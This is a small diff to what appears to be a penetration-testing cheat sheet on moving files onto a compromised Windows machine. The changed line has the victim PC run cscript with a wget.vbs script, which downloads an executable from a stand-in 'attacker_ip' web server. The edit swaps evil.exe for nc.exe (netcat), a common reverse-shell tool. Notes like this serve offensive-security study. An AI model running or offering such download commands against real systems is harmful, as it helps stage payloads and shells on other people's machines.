@@ -31,4 +31,4 @@ To create wget.ws in victim PC
 
 ## In victim PC
 To run wget.vbs to download file from attacker's web server
-* cscript wget.vbs http://attacker_ip/evil.exe evil.exe
+* cscript wget.vbs http://attacker_ip/nc.exe nc.exe
